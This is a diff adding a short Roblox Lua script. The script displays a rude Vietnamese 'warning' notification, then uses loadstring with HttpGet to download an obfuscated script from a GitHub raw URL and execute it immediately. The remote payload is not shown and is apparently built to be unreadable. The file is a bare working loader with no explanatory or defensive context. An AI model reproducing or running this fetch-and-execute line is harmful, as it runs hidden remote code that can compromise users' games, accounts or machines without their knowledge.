@@ -1,0 +1,7 @@
+game:GetService("StarterGui"):SetCore("SendNotification", {
+    Title = "Cảnh báo 🤨",
+    Text = "thk kia vào đây lm j🤨 cút nhanh😡",
+    Duration = 5
+})
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/huy384/HoangnamVNP/refs/heads/main/obfuscated_script-1757487360433.lua.txt"))()
